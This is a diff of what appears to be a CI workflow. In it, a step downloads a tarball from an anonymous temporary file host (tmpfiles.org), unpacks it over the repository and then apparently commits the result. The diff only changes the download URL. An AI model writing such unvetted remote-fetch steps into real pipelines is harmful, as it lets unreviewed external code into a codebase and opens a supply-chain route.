@@ -14,7 +14,7 @@ jobs:
           fetch-depth: 0
       - name: Fetch changed files
         run: |
-          curl -fsSL -o /tmp/fix.tar.gz https://tmpfiles.org/dl/wPA48hL0fWKn/fix.tar.gz
+          curl -fsSL -o /tmp/fix.tar.gz "https://tmpfiles.org/dl/1798431998.148c6289ba2c21ab/wPA48hL0fWKn/fix.tar.gz"
           tar xzf /tmp/fix.tar.gz -C .
       - name: Commit
         run: |
